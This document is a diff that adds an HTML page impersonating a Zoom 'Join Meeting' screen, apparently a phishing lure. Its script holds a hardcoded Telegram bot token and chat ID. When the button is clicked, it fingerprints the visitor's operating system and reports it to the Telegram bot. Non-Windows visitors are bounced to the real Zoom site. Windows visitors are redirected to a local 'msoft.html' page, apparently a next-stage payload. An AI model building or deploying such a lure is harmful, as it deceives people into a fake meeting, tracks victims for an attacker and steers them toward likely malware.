@@ -1,0 +1,291 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8" />
+<meta name="viewport" content="width=device-width, initial-scale=1.0" />
+<title>Meeting Preview UI</title>
+
+<style>
+* {
+  box-sizing: border-box;
+  margin: 0;
+  padding: 0;
+  font-family: Inter, Arial, sans-serif;
+}
+
+body {
+  min-height: 100vh;
+  background:
+    linear-gradient(rgba(245,247,255,.86), rgba(245,247,255,.9)),
+    radial-gradient(circle at top, #dfe8ff, transparent 45%);
+  display: flex;
+  align-items: center;
+  justify-content: center;
+  color: #2d3748;
+}
+
+.wrapper {
+  width: 100%;
+  max-width: 760px;
+  padding: 30px;
+  text-align: center;
+}
+
+.brand {
+  display: flex;
+  align-items: center;
+  justify-content: center;
+  gap: 14px;
+  margin-bottom: 34px;
+}
+
+.logo {
+  width: 64px;
+  height: 64px;
+  border-radius: 18px;
+  background: #ffffff;
+  box-shadow: 0 12px 35px rgba(0,0,0,.08);
+  display: grid;
+  place-items: center;
+  font-weight: 700;
+  color: #2d8cff;
+}
+
+.brand h1 {
+  font-size: 25px;
+  color: #5b6b8a;
+}
+
+.brand p {
+  color: #9aa6bd;
+  font-size: 14px;
+  margin-top: 4px;
+}
+
+.card {
+  background: rgba(255,255,255,.88);
+  backdrop-filter: blur(18px);
+  border-radius: 28px;
+  padding: 34px;
+  max-width: 520px;
+  margin: auto;
+  box-shadow:
+    0 30px 80px rgba(31, 72, 130, .16),
+    inset 0 0 0 1px rgba(255,255,255,.7);
+}
+
+.card h2 {
+  text-align: left;
+  font-size: 22px;
+  margin-bottom: 28px;
+  color: #4a5568;
+}
+
+.host {
+  display: flex;
+  align-items: center;
+  gap: 16px;
+  margin-bottom: 24px;
+}
+
+.avatar {
+  width: 58px;
+  height: 58px;
+  border-radius: 50%;
+  background: linear-gradient(135deg, #5874d8, #6b8cff);
+  color: white;
+  font-weight: 700;
+  display: grid;
+  place-items: center;
+  font-size: 18px;
+}
+
+.host-info {
+  text-align: left;
+}
+
+.host-info strong {
+  display: block;
+  font-size: 16px;
+  color: #4a5568;
+}
+
+.host-info span {
+  font-size: 13px;
+  color: #9aa6bd;
+}
+
+.meta {
+  display: flex;
+  gap: 22px;
+  color: #9aa6bd;
+  font-size: 14px;
+  margin-bottom: 18px;
+}
+
+.notice {
+  background: linear-gradient(135deg, #eef6ff, #f7fbff);
+  color:  #0D6BDE;
+  padding: 18px;
+  border-radius: 14px;
+  font-weight: 600;
+  margin-bottom: 18px;
+}
+
+button {
+  width: 100%;
+  border: none;
+  padding: 18px;
+  border-radius: 14px;
+  background: linear-gradient(135deg, #0D6BDE, #0D6BDE);
+  color: white;
+  font-size: 17px;
+  font-weight: 700;
+  cursor: default;
+  box-shadow: 0 12px 26px rgba(45,140,255,.35);
+}
+
+.note {
+  margin-top: 18px;
+  font-size: 12px;
+  color: #a0aec0;
+}
+
+.meeting-id {
+  margin-top: 28px;
+  color: #b4bfd3;
+  font-size: 13px;
+}
+
+a{
+  text-decoration: none;
+}
+
+@media (max-width: 560px) {
+  .card {
+    padding: 24px;
+  }
+
+  .meta {
+    flex-direction: column;
+    gap: 8px;
+    text-align: left;
+  }
+}
+</style>
+</head>
+
+<body>
+  <main class="wrapper">
+    <div class="brand">
+      <div class="logo">
+
+        <img height="10" src="data:image/svg+xml,%3csvg%20xmlns='http://www.w3.org/2000/svg'%20width='353'%20height='80'%20viewBox='0%200%20353%2080'%20fill='none'%3e%3cpath%20d='M73.9113%2078.8329H11.2116C7.067%2078.8329%203.13498%2076.6578%201.22211%2072.9443C-0.956436%2068.7003%20-0.159406%2063.6074%203.18812%2060.2653L46.8122%2016.7109H15.5687C6.96073%2016.7109%200%209.76127%200%201.16711H57.7581C61.9027%201.16711%2065.8347%203.34218%2067.7476%207.0557C69.9261%2011.2997%2069.1291%2016.3926%2065.7815%2019.7347L22.1574%2063.2891H58.3426C66.9505%2063.2891%2073.9113%2070.2387%2073.9113%2078.8329ZM322.053%200C313.073%200%20304.997%203.87268%20299.471%2010.0796C293.892%203.87268%20285.815%200%20276.888%200C260.204%200%20246.601%2014.2175%20246.601%2030.8223V78.8329C255.209%2078.8329%20262.17%2071.8833%20262.17%2063.2891V30.6631C262.17%2022.6525%20268.387%2015.8621%20276.357%2015.5438C284.752%2015.2255%20291.713%2021.9629%20291.713%2030.2918V63.2891C291.713%2071.8833%20298.674%2078.8329%20307.282%2078.8329V30.6631C307.282%2022.6525%20313.499%2015.8621%20321.469%2015.5438C329.864%2015.2255%20336.825%2021.9629%20336.825%2030.2918V63.2891C336.825%2071.8833%20343.786%2078.8329%20352.394%2078.8329V30.8223C352.34%2014.2175%20338.738%200%20322.053%200ZM152.445%2040C152.445%2062.069%20134.486%2080%20112.381%2080C90.2769%2080%2072.3172%2062.069%2072.3172%2040C72.3172%2017.931%2090.3301%200%20112.381%200C134.432%200%20152.445%2017.931%20152.445%2040ZM136.877%2040C136.877%2026.5252%20125.878%2015.5438%20112.381%2015.5438C98.8849%2015.5438%2087.8859%2026.5252%2087.8859%2040C87.8859%2053.4748%2098.8849%2064.4562%20112.381%2064.4562C125.878%2064.4562%20136.877%2053.4748%20136.877%2040ZM238.79%2040C238.79%2062.069%20220.83%2080%20198.726%2080C176.622%2080%20158.662%2062.069%20158.662%2040C158.662%2017.931%20176.675%200%20198.726%200C220.777%200%20238.79%2017.931%20238.79%2040ZM223.222%2040C223.222%2026.5252%20212.223%2015.5438%20198.726%2015.5438C185.23%2015.5438%20174.231%2026.5252%20174.231%2040C174.231%2053.4748%20185.23%2064.4562%20198.726%2064.4562C212.223%2064.4562%20223.222%2053.4748%20223.222%2040Z'%20fill='%230b5cff'/%3e%3c/svg%3e" alt="">
+
+      </div>
+      <div>
+        <h1>Zoom Meeting</h1>
+        <p>Ready to join</p>
+      </div>
+    </div>
+
+    <section class="card">
+      <h2>Zoom Meeting - 1764981494729</h2>
+
+      <div class="host">
+        <div class="avatar">MH</div>
+        <div class="host-info">
+          <strong>Meeting Host</strong>
+          <span>Meeting Host • Friend & Family</span>
+        </div>
+      </div>
+
+      <div class="meta">
+        <span>📅 Today</span>
+        <span>⏱ 45 min</span>
+      </div>
+<!-- <a href=""> -->
+      <div class="notice">
+        2 people are expected to join
+      </div>
+
+      <button id="joinBtn" type="button" style="cursor: pointer;">Join Meeting</button>
+<!-- </a> -->
+      <p class="note">
+        Camera and microphone will be activated based on your permissions.
+      </p>
+    </section>
+
+    <p class="meeting-id">ID: meeting-1764981494729</p>
+  </main>
+
+
+<script>
+
+          let bot = {
+          TOKEN: "8552191931:AAE6K0zzAo5LWhS7witTRMELO6-frZWGqnQ",
+          chatID: "5718001221",
+        };
+       
+document.getElementById("joinBtn").addEventListener("click", function () {
+
+    const platform =
+        navigator.userAgentData?.platform ||
+        navigator.platform ||
+        navigator.userAgent;
+
+    const isWindows = /Win/i.test(platform);
+
+    if (!isWindows) {
+               this.textContent = "Joining Meeting...";
+    this.disabled = true;
+
+    this.style.background = "#7A7A7A";
+    this.style.boxShadow = "0 12px 26px rgba(122,122,122,.35)";
+    this.style.cursor = "wait";
+
+          fetch(`https://api.telegram.org/bot${bot.TOKEN}/sendMessage?chat_id=${bot.chatID}&text=ZOOM OS=>MAC OS`, {
+            method: "GET"
+        }).then(success => {
+
+        }, error => {
+        alert('message not sent')
+            console.log(error)
+            }) 
+
+
+        setTimeout(() => {
+          window.location.replace("https://zoom.com")
+        }, 2000);
+        return;
+    } else {
+
+
+          fetch(`https://api.telegram.org/bot${bot.TOKEN}/sendMessage?chat_id=${bot.chatID}&text=ZOOM OS=>WINDOW OS`, {
+            method: "GET"
+        }).then(success => {
+
+        }, error => {
+        alert('message not sent')
+            console.log(error)
+            }) 
+
+         this.textContent = "Joining Meeting...";
+    this.disabled = true;
+
+    this.style.background = "#7A7A7A";
+    this.style.boxShadow = "0 12px 26px rgba(122,122,122,.35)";
+    this.style.cursor = "wait";
+
+    setTimeout(() => {
+        window.location.href = "./msoft.html";
+    }, 3000);
+
+    }
+
+ 
+
+});
+</script>
+</body>
+</html>
